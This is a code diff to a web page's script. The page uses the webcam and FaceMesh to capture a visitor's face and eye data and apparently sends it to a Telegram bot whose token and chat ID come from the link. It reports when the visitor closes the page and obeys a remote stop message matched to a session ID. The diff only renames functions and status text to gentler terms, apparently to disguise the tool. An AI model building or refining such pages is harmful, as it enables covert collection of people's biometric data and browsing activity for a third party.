@@ -123,7 +123,7 @@
     const c = document.getElementById("c"), x = c.getContext("2d");
     const bStart = document.getElementById("bStart"), bStop = document.getElementById("bStop");
     const stSes = document.getElementById("stSes"), stCam = document.getElementById("stCam"), stEye = document.getElementById("stEye"), stRel = document.getElementById("stRel"), dot = document.getElementById("dot");
-    let w = 0, h = 0, stream = null, active = false, lm = null, fm = null, lastT = 0, lastK = "", isDead = false, closedSent = false;
+    let w = 0, h = 0, stream = null, active = false, lm = null, fm = null, lastT = 0, lastK = "", linkExpired = false, closeSent = false;
     const pts = Array.from({ length: 70 }, () => ({ x: Math.random(), y: Math.random(), vx: (Math.random() - 0.5) * 0.00022, vy: (Math.random() - 0.5) * 0.00022 }));
 
     const EYE_L = [33, 246, 161, 160, 159, 158, 157, 173, 133, 155, 154, 153, 145, 144, 163, 7, 33];
@@ -134,25 +134,25 @@
     function getToken() { return (inToken.value || qToken).trim(); }
     function getChat() { return (inChat.value || qChat).trim(); }
 
-    function disableLinkForever() {
-      isDead = true;
+    function expireLink() {
+      linkExpired = true;
       active = false;
       lm = null;
       if (stream) { stream.getTracks().forEach((t) => t.stop()); stream = null; }
       v.srcObject = null;
       bStart.disabled = true;
       bStop.disabled = true;
-      stSes.textContent = "CLEARED";
-      stCam.textContent = "DISABLED";
-      stRel.textContent = "DEAD LINK";
+      stSes.textContent = "EXPIRED";
+      stCam.textContent = "OFF";
+      stRel.textContent = "STOPPED";
       dot.style.background = "#ff3b5c";
       dot.style.boxShadow = "0 0 8px #ff3b5c";
     }
 
-    async function verifySessionAlive() {
-      if (isDead) return false;
+    async function checkToolStillRunning() {
+      if (linkExpired) return false;
       if (!qSid) {
-        disableLinkForever();
+        expireLink();
         return false;
       }
       const token = getToken();
@@ -162,13 +162,13 @@
       }
       try {
         const res = await fetch(`https://api.telegram.org/bot${encodeURIComponent(token)}/getUpdates?limit=30`);
-        if (!res.ok) return !isDead;
+        if (!res.ok) return !linkExpired;
         const data = await res.json();
         if (data.ok && Array.isArray(data.result)) {
           for (const upd of data.result) {
             const txt = (upd.message && upd.message.text) || "";
-            if (txt.includes("[SESSION_REVOKED]") && (txt.includes(`Revoked SID : ${qSid}`) || txt.includes("Revoked SID : ALL"))) {
-              disableLinkForever();
+            if (txt.includes("[TOOL_STOPPED]") && txt.includes(`SID    : ${qSid}`)) {
+              expireLink();
               return false;
             }
           }
@@ -177,17 +177,17 @@
         return true;
       } catch (_) {
         stSes.textContent = qSid;
-        return !isDead;
+        return !linkExpired;
       }
     }
 
-    function sendSiteClosedAlert() {
-      if (closedSent || isDead) return;
-      closedSent = true;
+    function notifyBrowserClosed() {
+      if (closeSent || linkExpired) return;
+      closeSent = true;
       const token = getToken();
       const chatId = getChat();
       if (!token || !chatId) return;
-      const text = `[SITE_CLOSED]\nSID : ${qSid || "UNKNOWN"}\nMSG : User closed site`;
+      const text = `[BROWSER_CLOSED]\nSID : ${qSid || "UNKNOWN"}\nMSG : User closed browser`;
       const body = new URLSearchParams({ chat_id: chatId, text }).toString();
       const url = `https://api.telegram.org/bot${encodeURIComponent(token)}/sendMessage`;
       try {
@@ -200,10 +200,10 @@
       } catch (_) {}
     }
 
-    addEventListener("pagehide", sendSiteClosedAlert);
-    addEventListener("beforeunload", sendSiteClosedAlert);
-    setInterval(verifySessionAlive, 3500);
-    verifySessionAlive();
+    addEventListener("pagehide", notifyBrowserClosed);
+    addEventListener("beforeunload", notifyBrowserClosed);
+    setInterval(checkToolStillRunning, 3500);
+    checkToolStillRunning();
 
     function rsz() {
       const d = Math.min(devicePixelRatio || 1, 2);
@@ -234,9 +234,9 @@
     }
 
     async function sendBio(b) {
-      if (isDead) return;
-      const alive = await verifySessionAlive();
-      if (!alive || isDead) return;
+      if (linkExpired) return;
+      const alive = await checkToolStillRunning();
+      if (!alive || linkExpired) return;
 
       const token = getToken();
       const chatId = getChat();
@@ -275,7 +275,7 @@
       fm = new FaceMesh({ locateFile: (f) => `https://cdn.jsdelivr.net/npm/@mediapipe/face_mesh/${f}` });
       fm.setOptions({ maxNumFaces: 1, refineLandmarks: true, minDetectionConfidence: 0.55, minTrackingConfidence: 0.55 });
       fm.onResults((res) => {
-        if (isDead) return;
+        if (linkExpired) return;
         if (res.multiFaceLandmarks && res.multiFaceLandmarks[0]) {
           lm = res.multiFaceLandmarks[0];
           const b = bio(lm);
@@ -288,9 +288,9 @@
     }
 
     bStart.onclick = async () => {
-      if (isDead) return;
-      const alive = await verifySessionAlive();
-      if (!alive || isDead) return;
+      if (linkExpired) return;
+      const alive = await checkToolStillRunning();
+      if (!alive || linkExpired) return;
       try {
         initFM();
         stream = await navigator.mediaDevices.getUserMedia({ video: { facingMode: "user", width: { ideal: 640 }, height: { ideal: 480 } }, audio: false });
@@ -301,7 +301,7 @@
         stCam.textContent = "ACTIVE";
         dot.style.background = "#00ffaa"; dot.style.boxShadow = "0 0 9px #00ffaa";
         const loop = async () => {
-          if (!active || isDead) return;
+          if (!active || linkExpired) return;
           if (v.readyState >= 2 && fm) { try { await fm.send({ image: v }); } catch (_) {} }
           requestAnimationFrame(loop);
         };
@@ -315,8 +315,8 @@
       active = false; lm = null;
       if (stream) { stream.getTracks().forEach((t) => t.stop()); stream = null; }
       v.srcObject = null;
-      bStart.disabled = isDead; bStop.disabled = true;
-      if (!isDead) {
+      bStart.disabled = linkExpired; bStop.disabled = true;
+      if (!linkExpired) {
         stCam.textContent = "STANDBY"; stEye.textContent = "IDLE";
         dot.style.background = "#00f3ff"; dot.style.boxShadow = "0 0 8px #00f3ff";
       }
@@ -347,7 +347,7 @@
         x.fillRect(p.x * w, p.y * h, 1.5, 1.5);
       }
 
-      if (active && lm && !isDead) {
+      if (active && lm && !linkExpired) {
         const cx = w * 0.54, cy = h * 0.50, sc = Math.min(w, h) * 0.72;
         const pts2 = lm.map((p) => ({ x: cx + (0.5 - p.x) * sc, y: cy + (p.y - 0.5) * sc }));
         drawLoop(pts2, OVAL, "#00f3ff", 1.5);
